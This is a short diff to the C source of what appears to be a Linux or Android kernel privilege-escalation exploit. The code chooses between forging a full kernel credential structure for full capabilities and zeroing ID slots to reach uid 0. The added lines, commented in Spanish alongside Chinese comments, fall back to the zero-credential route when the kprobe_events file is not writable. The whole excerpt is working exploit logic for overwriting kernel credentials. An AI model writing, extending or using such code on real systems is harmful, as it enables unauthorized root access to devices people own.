@@ -4682,6 +4682,22 @@ int plant_run(uint64_t slide, uint64_t task, const char *target_kind,
 		 *   g_fake_cred = 1（默认）→ 伪造完整 cred，拿到 FULLCAP
 		 *   g_fake_cred = 0        → 零写 id 槽，只能 uid=0、无 caps
 		 */
+		/*
+		 * 【lagos】fake-cred necesita el oráculo kprobe sobre
+		 * __set_task_comm (autoverificación del holder). Si
+		 * kprobe_events no es escribible —el DAC 0640
+		 * root:readtracefs sobrevive a SELinux permissive— no hay
+		 * oráculo: fallback a la ruta de cero-escritura, que sólo
+		 * necesita la dirección del cred (records kmem) y completa
+		 * el resto de ids con setresuid una vez uid==0.
+		 */
+		if (g_fake_cred &&
+		    access(MIRO_KPROBE_EVENTS, W_OK) != 0) {
+			LOG("[cred] kprobe_events no escribible: fake-cred "
+			    "(FULLCAP) no disponible sin kprobes");
+			LOG("[cred] fallback a zero-cred (uid=0, sin caps)");
+			g_fake_cred = 0;
+		}
 		if (g_fake_cred)
 			return plant_fake_creds(attempts);
 		return plant_zero_creds(attempts, g_exec_sh);
